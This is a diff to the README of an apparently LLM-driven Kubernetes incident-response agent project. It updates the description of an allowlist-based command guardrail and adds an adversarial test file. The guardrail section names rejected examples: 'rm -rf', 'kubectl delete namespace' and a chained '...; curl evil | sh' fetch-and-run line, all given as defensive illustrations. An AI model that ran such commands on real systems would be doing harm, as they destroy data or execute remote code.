@@ -43,7 +43,7 @@ graph TD;
 ### Production Engineering Mechanics Demonstrated
 1. **True Async Concurrency (`Send` API + `AsyncPostgresSaver`):** `planner` dynamically dispatches concurrent `investigate` coroutines across Kubernetes logs, Git commits, and metrics on the `asyncio` event loop.
 2. **Head+Tail Bounded Context Reducer (`bounded_findings_reducer`):** Instead of appending unbounded stack traces into state forever, a custom reducer deduplicates entries, preserves the head (service/timestamp metadata) and tail (root exceptions/exit codes) of oversized logs, and maintains a sliding window of the most recent evidence.
-3. **Deterministic Security Guardrails & Self-Correction (`guardrails.py`):** Before a proposed CLI command can reach a human operator, a regex denylist and command-prefix allowlist validate it. Unsafe LLM proposals (e.g., `rm -rf` or `kubectl delete namespace`) are rejected deterministically and routed back to `synthesizer` with policy feedback to self-correct.
+3. **Deterministic Security Guardrails & Self-Correction (`guardrails.py`):** Before a proposed CLI command can reach a human operator, a strict allowlist grammar validates it: exact permitted `kubectl` forms (rollout undo/restart/status, bounded scale, single-pod delete, literal `set env`), no shell metacharacters, no namespace/context/selector flags, and a short denylist that names the obvious destructive patterns. Unsafe LLM proposals (e.g., `rm -rf`, `kubectl delete namespace`, or `...; curl evil | sh`) are rejected deterministically and routed back to `synthesizer` with policy feedback to self-correct.
 4. **Confidence-Gated Cycles with Hard Bounds:** `synthesizer` uses Pydantic structured outputs. If `confidence_score < 0.8`, conditional edges loop back to `planner` for targeted deeper log inspection—strictly capped at `iteration >= 3` to guarantee termination.
 5. **Native Human-in-the-Loop (`interrupt()`) & Time-Travel Debugging:** Execution checkpoints to PostgreSQL and halts cleanly without holding open threads or HTTP connections. Operators can kill the worker process (`Ctrl+C`), resume seamlessly via CLI or stateless webhooks by `thread_id`, or rewind history (`aget_state_history`) to fork state and replay alternate remediations.
 
@@ -137,7 +137,7 @@ langgraph-incident-sentinel/
 │   ├── __init__.py
 │   ├── config.py               # Lazy LLM factory & .env loading (import-safe, no credentials)
 │   ├── state.py                # TypedDict state schema & head+tail bounded reducer
-│   ├── guardrails.py           # Deterministic CLI command security & denylist policy
+│   ├── guardrails.py           # Deterministic CLI command allowlist grammar & denylist policy
 │   ├── tools.py                # Async mock K8s, Git, and metrics observability tools
 │   ├── nodes.py                # Async planner, workers, structured synthesizer, HITL node
 │   ├── graph.py                # StateGraph wiring, Send() map-reduce, cycle & safety edges
@@ -149,5 +149,6 @@ langgraph-incident-sentinel/
 └── tests/
     ├── __init__.py
     ├── test_graph_routing.py   # Offline async pytest suite for routing, reducers & guardrails
+    ├── test_guardrails.py      # Adversarial grammar tests: chaining, substitution, scope escapes
     └── test_api.py             # Async HTTP lifecycle tests for alert & approval webhooks
 ```
